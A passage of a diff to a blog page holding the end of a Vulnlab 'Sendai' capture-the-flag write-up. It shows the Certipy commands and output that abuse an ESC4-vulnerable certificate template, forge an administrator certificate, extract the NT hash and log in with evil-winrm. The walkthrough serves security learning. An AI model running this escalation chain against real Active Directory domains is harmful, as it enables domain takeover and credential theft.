+[+] Trying to resolve &#x27;dc.sendai.vl&#x27; at &#x27;10.10.79.192&#x27;
+[*] Trying to get CA configuration for &#x27;sendai-DC-CA&#x27; via CSRA
+[+] Trying to get DCOM connection for: 10.10.79.192
+[!] Got error while trying to get CA configuration for &#x27;sendai-DC-CA&#x27; via CSRA: CASessionError: code: 0x80070005 - E_ACCESSDENIED - General access denied error.
+[*] Trying to get CA configuration for &#x27;sendai-DC-CA&#x27; via RRP
+[!] Failed to connect to remote registry. Service should be starting now. Trying again...
+[+] Connected to remote registry at &#x27;dc.sendai.vl&#x27; (10.10.79.192)
+[*] Got CA configuration for &#x27;sendai-DC-CA&#x27;
+[+] Resolved &#x27;dc.sendai.vl&#x27; from cache: 10.10.79.192
+[+] Connecting to 10.10.79.192:80
+[*] Saved BloodHound data to &#x27;20240317113517_Certipy.zip&#x27;. Drag and drop the file into the BloodHound GUI from @ly4k
+[+] Adding Domain Computers to list of current user&#x27;s SIDs
+[*] Saved text output to &#x27;20240317113517_Certipy.txt&#x27;
+[*] Saved JSON output to &#x27;20240317113517_Certipy.json&#x27;</pre></div></figure>
 <h2 id="ESC4"><a href="#ESC4" class="headerlink" title="ESC4"></a>ESC4</h2><p>This is the part of the Certipy output that matters</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">                                        SENDAI.VL\Enterprise Admins</span><br><span class="line">                                        SENDAI.VL\Administrator</span><br><span class="line">                                        SENDAI.VL\ca-operators</span><br><span class="line">      Write Property Principals       : SENDAI.VL\Domain Admins</span><br><span class="line">                                        SENDAI.VL\Enterprise Admins</span><br><span class="line">                                        SENDAI.VL\Administrator</span><br><span class="line">                                        SENDAI.VL\ca-operators</span><br><span class="line">  [!] Vulnerabilities</span><br><span class="line">    ESC4                              : &#x27;SENDAI.VL\\ca-operators&#x27; has dangerous permissions</span><br><span class="line">1</span><br><span class="line">  Template Name                       : KerberosAuthentication</span><br><span class="line">  Display Name                        : Kerberos Authentication</span><br><span class="line">  Certificate Authorities             : sendai-DC-CA</span><br><span class="line">  Enabled                             : True</span><br><span class="line">  Client Authentication               : True</span><br><span class="line">  Enrollment Agent                    : False</span><br><span class="line">  Any Purpose                         : False</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>                                        SENDAI.VL\Enterprise Admins
+                                        SENDAI.VL\Administrator
+                                        SENDAI.VL\ca-operators
+      Write Property Principals       : SENDAI.VL\Domain Admins
+                                        SENDAI.VL\Enterprise Admins
+                                        SENDAI.VL\Administrator
+                                        SENDAI.VL\ca-operators
+  [!] Vulnerabilities
+    ESC4                              : &#x27;SENDAI.VL\\ca-operators&#x27; has dangerous permissions
+1
+  Template Name                       : KerberosAuthentication
+  Display Name                        : Kerberos Authentication
+  Certificate Authorities             : sendai-DC-CA
+  Enabled                             : True
+  Client Authentication               : True
+  Enrollment Agent                    : False
+  Any Purpose                         : False</pre></div></figure>
 <p>From the Certipy output, we can see that the <code class="nb">SendaiComputer</code> template is vulnerable to ESC4. We can refer to this HackTricks article <a target="_blank" rel="noopener" href="https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/domain-escalation#vulnerable-certificate-template-access-control-esc4">Vulnerable Certificate Template Access Control - ESC4</a> or this YouTube video <a target="_blank" rel="noopener" href="https://www.youtube.com/watch?v=EuQ6jiKK7q0">AD CS ESC4 Privilege Escalation Tutorial</a> which explains how to abuse ESC4.</p>
 <h3 id="Abuse"><a href="#Abuse" class="headerlink" title="Abuse"></a>Abuse</h3><p>The first step is to make the certificate vulnerable to ESC1</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy template -username clifford.davey@sendai.vl -password &lt;REDACTED&gt; -template SendaiComputer -save-old -dc-ip 10.10.79.192</span><br><span class="line is-out">Certipy v4.8.2 - by Oliver Lyak (ly4k)</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Saved old configuration for &#x27;SendaiComputer&#x27; to &#x27;SendaiComputer.json&#x27;</span><br><span class="line is-out">[*] Updating certificate template &#x27;SendaiComputer&#x27;</span><br><span class="line is-out">[*] Successfully updated &#x27;SendaiComputer&#x27;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy template -username clifford.davey@sendai.vl -password &lt;REDACTED&gt; -template SendaiComputer -save-old -dc-ip 10.10.79.192</span>
+Certipy v4.8.2 - by Oliver Lyak (ly4k)
+
+[*] Saved old configuration for &#x27;SendaiComputer&#x27; to &#x27;SendaiComputer.json&#x27;
+[*] Updating certificate template &#x27;SendaiComputer&#x27;
+[*] Successfully updated &#x27;SendaiComputer&#x27;</pre></div></figure>
 <p>Now, if we run the Certipy find command again, it will indicate that the template is vulnerable to ESC1. ESC2, ESC3 and ESC4</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">...</span><br><span class="line">        Owner                           : SENDAI.VL\Administrator</span><br><span class="line">        Full Control Principals         : SENDAI.VL\Authenticated Users</span><br><span class="line">        Write Owner Principals          : SENDAI.VL\Authenticated Users</span><br><span class="line">        Write Dacl Principals           : SENDAI.VL\Authenticated Users</span><br><span class="line">        Write Property Principals       : SENDAI.VL\Authenticated Users</span><br><span class="line">    [!] Vulnerabilities</span><br><span class="line">      ESC1                              : &#x27;SENDAI.VL\\Authenticated Users&#x27; can enroll, enrollee supplies subject and template allows client authentication</span><br><span class="line">      ESC2                              : &#x27;SENDAI.VL\\Authenticated Users&#x27; can enroll and template can be used for any purpose</span><br><span class="line">      ESC3                              : &#x27;SENDAI.VL\\Authenticated Users&#x27; can enroll and template has Certificate Request Agent EKU set</span><br><span class="line">      ESC4                              : &#x27;SENDAI.VL\\Authenticated Users&#x27; has dangerous permissions</span><br><span class="line">...</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>...
+        Owner                           : SENDAI.VL\Administrator
+        Full Control Principals         : SENDAI.VL\Authenticated Users
+        Write Owner Principals          : SENDAI.VL\Authenticated Users
+        Write Dacl Principals           : SENDAI.VL\Authenticated Users
+        Write Property Principals       : SENDAI.VL\Authenticated Users
+    [!] Vulnerabilities
+      ESC1                              : &#x27;SENDAI.VL\\Authenticated Users&#x27; can enroll, enrollee supplies subject and template allows client authentication
+      ESC2                              : &#x27;SENDAI.VL\\Authenticated Users&#x27; can enroll and template can be used for any purpose
+      ESC3                              : &#x27;SENDAI.VL\\Authenticated Users&#x27; can enroll and template has Certificate Request Agent EKU set
+      ESC4                              : &#x27;SENDAI.VL\\Authenticated Users&#x27; has dangerous permissions
+...</pre></div></figure>
 <h2 id="ESC1"><a href="#ESC1" class="headerlink" title="ESC1"></a>ESC1</h2><p>Request a certificate from the template with the UPN of the administrator</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy req -username clifford.davey@sendai.vl -password &lt;REDACTED&gt; -ca sendai-DC-CA -target dc.sendai.vl -template SendaiComputer -upn administrator@sendai.vl</span><br><span class="line is-out">Certipy v4.8.2 - by Oliver Lyak (ly4k)</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Requesting certificate via RPC</span><br><span class="line is-out">[*] Successfully requested certificate</span><br><span class="line is-out">[*] Request ID is 4</span><br><span class="line is-out">[*] Got certificate with UPN &#x27;administrator@sendai.vl&#x27;</span><br><span class="line is-out">[*] Certificate has no object SID</span><br><span class="line is-out">[*] Saved certificate and private key to &#x27;administrator.pfx&#x27;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy req -username clifford.davey@sendai.vl -password &lt;REDACTED&gt; -ca sendai-DC-CA -target dc.sendai.vl -template SendaiComputer -upn administrator@sendai.vl</span>
+Certipy v4.8.2 - by Oliver Lyak (ly4k)
+
+[*] Requesting certificate via RPC
+[*] Successfully requested certificate
+[*] Request ID is 4
+[*] Got certificate with UPN &#x27;administrator@sendai.vl&#x27;
+[*] Certificate has no object SID
+[*] Saved certificate and private key to &#x27;administrator.pfx&#x27;</pre></div></figure>
 <p>That was successful, we got the <code class="nb">administrator.pfx</code> file, which we can use to obtain a TGT and the NTLM hash for the administrator user</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy auth -pfx administrator.pfx -domain sendai.vl -username administrator -dc-ip 10.10.79.192</span><br><span class="line is-out">Certipy v4.8.2 - by Oliver Lyak (ly4k)</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Using principal: administrator@sendai.vl</span><br><span class="line is-out">[*] Trying to get TGT...</span><br><span class="line is-out">[*] Got TGT</span><br><span class="line is-out">[*] Saved credential cache to &#x27;administrator.ccache&#x27;</span><br><span class="line is-out">[*] Trying to retrieve NT hash for &#x27;administrator&#x27;</span><br><span class="line is-out">[*] Got hash for &#x27;administrator@sendai.vl&#x27;: &lt;REDACTED&gt;:&lt;REDACTED&gt;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy auth -pfx administrator.pfx -domain sendai.vl -username administrator -dc-ip 10.10.79.192</span>
+Certipy v4.8.2 - by Oliver Lyak (ly4k)
+
+[*] Using principal: administrator@sendai.vl
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saved credential cache to &#x27;administrator.ccache&#x27;
+[*] Trying to retrieve NT hash for &#x27;administrator&#x27;
+[*] Got hash for &#x27;administrator@sendai.vl&#x27;: &lt;REDACTED&gt;:&lt;REDACTED&gt;</pre></div></figure>
 <p>With the NTLM hash for the administrator, we will connect over winrm and grab the root flag 🚩🐈</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>evil-winrm -i sendai.vl -u administrator -H &lt;REDACTED&gt;</span><br><span class="line is-out"></span><br><span class="line is-out">Evil-WinRM shell v3.5</span><br><span class="line is-out"></span><br><span class="line is-out">Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_proc() function is unimplemented on this machine</span><br><span class="line is-out"></span><br><span class="line is-out">Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion</span><br><span class="line is-out"></span><br><span class="line is-out">Info: Establishing connection to remote endpoint</span><br><span class="line is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\Users\Administrator\Documents&gt; </span>cat ..\desktop\root.txt</span><br><span class="line is-out">VL&#123;REDACTED&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>evil-winrm -i sendai.vl -u administrator -H &lt;REDACTED&gt;</span>
+
+Evil-WinRM shell v3.5
+
+Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_proc() function is unimplemented on this machine
+
+Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+
+Info: Establishing connection to remote endpoint
+<span class="is-cmd"><span class="m-prompt">*Evil-WinRM* PS C:\Users\Administrator\Documents&gt; </span>cat ..\desktop\root.txt</span>
+VL&#123;REDACTED&#125;</pre></div></figure>
 <p>That concludes this box. I hope you learned something new! 🐱</p>
 
-      </div>
-
-      <footer class="post-foot">
-        
-          <ul class="chips chips-lg"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/acl-abuse/">#acl abuse</a></li><li><a href="/tags/adcs/">#adcs</a></li><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/gmsa/">#gmsa</a></li><li><a href="/tags/esc4/">#esc4</a></li></ul>
-        
-
-        
-
-        
-          <nav class="adjacent" aria-label="More posts">
-            
-            
-              <a class="adjacent-link" href="/CrackMapExec-and-NetExec-Cheat-Sheet/" rel="prev" style="--h: 268">
-                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Older</span>
-                <span class="adjacent-title">NetExec Cheatsheet</span>
-              </a>
-            
-            
-              <a class="adjacent-link is-next" href="/Escape-Vulnlab/" rel="next" style="--h: 174">
-                <span class="adjacent-dir">Newer <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
-                <span class="adjacent-title">Escape - Vulnlab</span>
-              </a>
-            
-          </nav>
-        
-
-        
-          <section class="related">
-            <h2 class="section-label">Keep reading</h2>
-            <div class="related-grid">
-              
-                <a class="related-card" href="/Shibuya-Vulnlab/" style="--h: 194">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/shibuya-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Shibuya - Vulnlab</span>
-                  <time datetime="2025-04-07T22:25:48.000Z">Apr 7, 2025</time>
-                </a>
-              
-                <a class="related-card" href="/Redelegate-Vulnlab/" style="--h: 307">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/redelegate-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Redelegate - Vulnlab</span>
-                  <time datetime="2024-11-24T16:47:11.000Z">Nov 24, 2024</time>
-                </a>
-              
-                <a class="related-card" href="/Retro2-Vulnlab/" style="--h: 197">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/retro2-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Retro2 - Vulnlab</span>
-                  <time datetime="2024-08-25T18:53:34.000Z">Aug 25, 2024</time>
-                </a>
-              
-            </div>
-          </section>
-        
-
-        
-
-      </footer>
     </div>
 
-    
+    <footer class="post-foot">
       
-      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
-      <div class="toc-backdrop" data-toc-close></div>
-      <div class="post-side" id="toc" data-toc-panel>
-        <nav class="toc-box" data-toc aria-label="On this page">
-          <div class="toc-head">
-            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
-            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
-          </div>
-          <div class="toc-scroll" data-toc-scroll>
-            <div class="toc-inner" data-toc-inner>
-              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
-              <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#NMAP"><span class="toc-text">NMAP</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#SMB"><span class="toc-text">SMB</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Password-Change"><span class="toc-text">Password Change</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#GenericALL"><span class="toc-text">GenericALL</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#gMSA-Password"><span class="toc-text">gMSA Password</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#PrivEsc"><span class="toc-text">PrivEsc</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#ADCS"><span class="toc-text">ADCS</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ESC4"><span class="toc-text">ESC4</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Abuse"><span class="toc-text">Abuse</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ESC1"><span class="toc-text">ESC1</span></a></li></ol>
-            </div>
-          </div>
+        <ul class="post-tags" aria-label="Tags"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/acl-abuse/">#acl abuse</a></li><li><a href="/tags/adcs/">#adcs</a></li><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/gmsa/">#gmsa</a></li><li><a href="/tags/esc4/">#esc4</a></li></ul>
+      
+
+      
+        <nav class="adjacent" aria-label="More posts">
+          
+          <a href="/CrackMapExec-and-NetExec-Cheat-Sheet/" rel="prev"><small>Older</small><span>NetExec Cheatsheet</span></a>
+          <a class="is-next" href="/Escape-Vulnlab/" rel="next"><small>Newer</small><span>Escape - Vulnlab</span></a>
         </nav>
-      </div>
-    
+      
+
+      
+        <section class="related">
+          <h2>Keep reading</h2>
+          <ul><li><a href="/Shibuya-Vulnlab/">Shibuya - Vulnlab</a><time datetime="2025-04-07T22:25:48.000Z">Apr 2025</time></li><li><a href="/Redelegate-Vulnlab/">Redelegate - Vulnlab</a><time datetime="2024-11-24T16:47:11.000Z">Nov 2024</time></li><li><a href="/Retro2-Vulnlab/">Retro2 - Vulnlab</a><time datetime="2024-08-25T18:53:34.000Z">Aug 2024</time></li></ul>
+        </section>
+      
+
+      
+
+    </footer>
   </div>
+
+  
+    
+    <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="Contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+    <div class="toc-backdrop" data-toc-close></div>
+    <div class="post-side" id="toc" data-toc-panel>
+      <nav class="toc-box" data-toc aria-label="Contents">
+        <div class="toc-head">
+          <p>Contents</p>
+          <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+        </div>
+        <div class="toc-scroll" data-toc-scroll><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#NMAP"><span class="toc-text">NMAP</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#SMB"><span class="toc-text">SMB</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Password-Change"><span class="toc-text">Password Change</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#GenericALL"><span class="toc-text">GenericALL</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#gMSA-Password"><span class="toc-text">gMSA Password</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#PrivEsc"><span class="toc-text">PrivEsc</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#ADCS"><span class="toc-text">ADCS</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ESC4"><span class="toc-text">ESC4</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Abuse"><span class="toc-text">Abuse</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ESC1"><span class="toc-text">ESC1</span></a></li></ol></div>
+      </nav>
+    </div>
+  
 </article>
 
   </main>
   
 <footer class="site-footer">
-  <div class="footer-inner">
-    <div class="footer-brand">
-      
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-f)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
-      <p>&copy; 2023–2027 serioton</p>
-    </div>
-    <p class="footer-text">Posts are shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a></p>
+  <div class="wrap">
+    <p>&copy; 2023–2027 serioton</p>
+    
   </div>
 </footer>
-<button class="to-top" type="button" data-to-top aria-label="Back to top">
-  <svg class="to-top-ring" viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="18"/><circle class="to-top-fill" cx="20" cy="20" r="18" data-top-ring/></svg>
-  <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg>
-</button>
+<button class="to-top" type="button" data-to-top aria-label="Back to top"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg></button>
 
   <div class="search" data-search hidden
      data-index="/search.json"
@@ -377,7 +495,7 @@
 </div>
 
   
-<script src="/js/morpho.js" defer></script>
+<script src="/js/sumi.js" defer></script>
 
 
 
